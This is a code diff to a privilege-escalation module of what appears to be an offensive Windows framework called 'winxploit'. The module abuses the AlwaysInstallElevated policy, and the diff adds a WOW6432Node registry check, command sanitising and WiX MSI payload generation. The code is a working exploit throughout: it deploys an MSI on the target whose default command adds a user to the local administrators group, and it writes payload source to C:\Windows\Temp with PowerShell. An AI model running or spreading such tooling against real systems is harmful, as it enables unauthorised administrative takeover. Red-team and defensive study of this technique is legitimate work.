@@ -17,7 +17,6 @@ MITRE ATT&CK: T1548.002 (Abuse Elevation Control Mechanism: Bypass User Account 
 
 from __future__ import annotations
 
-import re
 from datetime import UTC, datetime
 from typing import Any
 
@@ -35,9 +34,17 @@ from winxploit.core.module_result import (
     CheckResult,
     ModuleResult,
 )
+from winxploit.utils.locale import get_reg_dword, sanitize_command_arg
+
+# Payload factory integration: use the WiX XML template for MSI generation.
+# Building the actual .msi from the WiX source requires WiX Toolset (candle +
+# light) or msitools (wixl) on the attack box.  The VBScript-based MSI
+# generator via Windows Installer COM remains the primary on-target approach.
+from winxploit.payload.templates.script_templates import generate_msi_payload
 
 # Registry paths for AlwaysInstallElevated
 _HKLM_KEY = r"HKLM\SOFTWARE\Policies\Microsoft\Windows\Installer"
+_HKLM_WOW64_KEY = r"HKLM\SOFTWARE\WOW6432Node\Policies\Microsoft\Windows\Installer"
 _HKCU_KEY = r"HKCU\SOFTWARE\Policies\Microsoft\Windows\Installer"
 _VALUE_NAME = "AlwaysInstallElevated"
 
@@ -73,7 +80,7 @@ class AlwaysInstallElevated(BaseModule):
     target_os = ["Windows"]
     required_privileges: list[str] = []
     required_access = RequiredAccess.LOCAL_SHELL
-    opsec_rating = OpsecRating.MEDIUM
+    opsec_rating = OpsecRating.HIGH
     opsec_artifacts = [
         "MSI installation (EventID 1033/1040 in Application log)",
         "msiexec.exe process creation",
@@ -114,17 +121,39 @@ class AlwaysInstallElevated(BaseModule):
             required=False,
             default="cmd.exe /c net localgroup administrators <user> /add",
         )
+        self.register_option(
+            name="GENERATE_WIX",
+            description=(
+                "Also generate WiX XML source via the payload factory and "
+                "save it alongside the MSI.  Requires WiX Toolset (candle + "
+                "light) or msitools (wixl) to compile into a real .msi.  "
+                "The WiX source is saved as an informational artifact; the "
+                "on-target VBScript MSI generator remains the primary method."
+            ),
+            option_type=OptionType.BOOLEAN,
+            required=False,
+            default=False,
+        )
 
     # ======================================================================
     # Lifecycle
     # ======================================================================
 
     async def check(self, session: Any) -> CheckResult:
-        """Non-destructive probe: verify both AlwaysInstallElevated keys are set."""
+        """Non-destructive probe: verify both AlwaysInstallElevated keys are set.
+
+        Checks both the native and WOW6432Node registry paths for 32-bit
+        compatibility.
+        """
         try:
             hklm_enabled = await self._check_registry_value(
                 session, _HKLM_KEY, _VALUE_NAME
             )
+            # Also check WOW6432Node for 32-bit policy path
+            if not hklm_enabled:
+                hklm_enabled = await self._check_registry_value(
+                    session, _HKLM_WOW64_KEY, _VALUE_NAME
+                )
             hkcu_enabled = await self._check_registry_value(
                 session, _HKCU_KEY, _VALUE_NAME
             )
@@ -168,12 +197,27 @@ class AlwaysInstallElevated(BaseModule):
             msi_path = self.get_option("MSI_PATH")
             command = self.get_option("COMMAND")
 
+            # Sanitize user-supplied command to prevent injection
+            if command:
+                try:
+                    command = sanitize_command_arg(command)
+                except ValueError as exc:
+                    return ModuleResult.failure(
+                        error=f"Invalid COMMAND value: {exc}",
+                        output="\n".join(output_lines),
+                    )
+
             # -- Verify the policy is enabled -----------------------------------
             output_lines.append("[*] Checking AlwaysInstallElevated policy...")
 
             hklm_enabled = await self._check_registry_value(
                 session, _HKLM_KEY, _VALUE_NAME
             )
+            # Also check WOW6432Node for 32-bit policy path
+            if not hklm_enabled:
+                hklm_enabled = await self._check_registry_value(
+                    session, _HKLM_WOW64_KEY, _VALUE_NAME
+                )
             hkcu_enabled = await self._check_registry_value(
                 session, _HKCU_KEY, _VALUE_NAME
             )
@@ -199,6 +243,8 @@ class AlwaysInstallElevated(BaseModule):
             output_lines.append("[+] Policy is fully enabled")
 
             # -- Deploy MSI -----------------------------------------------------
+            generate_wix = self.get_option("GENERATE_WIX")
+
             if msi_path:
                 # Upload user-supplied MSI
                 remote_msi = "C:\\Windows\\Temp\\winxploit_payload.msi"
@@ -228,6 +274,44 @@ class AlwaysInstallElevated(BaseModule):
                         output="\n".join(output_lines),
                     )
                 output_lines.append(f"[+] MSI generated at: {remote_msi}")
+
+            # Optionally generate and save WiX XML source via the payload
+            # factory.  This is an informational artifact that can be compiled
+            # into a more robust .msi using WiX Toolset or msitools.
+            if generate_wix and command:
+                wix_source = generate_msi_payload(command)
+                wix_remote = "C:\\Windows\\Temp\\winxploit_payload.wxs"
+                output_lines.append(
+                    "[*] Generating WiX XML source via payload factory ..."
+                )
+                # Write WiX source to target for reference
+                safe_wix = wix_source.replace("'", "''")
+                ps_wix = (
+                    f"Set-Content -Path '{wix_remote}' "
+                    f"-Value '{safe_wix}' -Force"
+                )
+                await self._exec(
+                    session,
+                    f'powershell.exe -NoProfile -Command "{ps_wix}"',
+                )
+                output_lines.append(
+                    f"[+] WiX XML source saved: {wix_remote}"
+                )
+                output_lines.append(
+                    "[*] To compile: candle payload.wxs && light payload.wixobj -o payload.msi"
+                )
+                output_lines.append(
+                    "[*] Or with msitools: wixl -o payload.msi payload.wxs"
+                )
+                artifacts.append(
+                    Artifact(
+                        artifact_type=ArtifactType.FILE,
+                        path=wix_remote,
+                        action=ArtifactAction.CREATED,
+                        cleanup_command=f'del /f "{wix_remote}"',
+                        description="WiX XML source for MSI payload (informational)",
+                    )
+                )
 
             self._msi_remote_path = remote_msi
             artifacts.append(
@@ -317,6 +401,9 @@ class AlwaysInstallElevated(BaseModule):
     ) -> bool:
         """Check if a registry DWORD value is set to ``1``.
 
+        Uses the locale-aware ``get_reg_dword`` helper to parse the
+        ``reg query`` output correctly across non-English Windows.
+
         Args:
             session: The active session.
             key_path: Full registry key path (e.g. ``HKLM\\...``).
@@ -330,15 +417,8 @@ class AlwaysInstallElevated(BaseModule):
         if rc != 0 or not stdout:
             return False
 
-        # Look for the value line: "    AlwaysInstallElevated    REG_DWORD    0x1"
-        for line in stdout.splitlines():
-            line = line.strip()
-            if value_name.lower() in line.lower():
-                # Check for 0x1 or 0x00000001
-                match = re.search(r"0x([0-9a-fA-F]+)", line)
-                if match:
-                    return int(match.group(1), 16) == 1
-        return False
+        dword_val = get_reg_dword(stdout, value_name)
+        return dword_val == 1
 
     async def _generate_msi_on_target(
         self, session: Any, command: str, output_path: str
